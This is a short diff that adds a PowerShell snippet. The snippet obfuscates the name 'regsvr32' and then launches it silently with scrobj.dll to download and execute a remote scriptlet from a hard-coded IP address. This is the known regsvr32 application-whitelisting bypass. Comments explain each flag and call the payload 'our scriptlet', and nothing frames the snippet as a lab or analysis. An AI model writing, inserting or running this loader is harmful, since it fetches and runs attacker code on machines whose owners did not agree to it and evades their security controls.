@@ -1,0 +1,10 @@
+# Scramble the binary and the arguments
+$r = "reg" + "svr32"
+$u = "http://45.153.34.225/k.sct"
+
+# /s = silent
+# /n = do not use DllRegisterServer
+# /u = unregister (this triggers the script via /i)
+# /i = the URL to our scriptlet
+# scrobj.dll = the handler for scriptlets
+Start-Process $r -ArgumentList "/s /n /u /i:$u scrobj.dll"
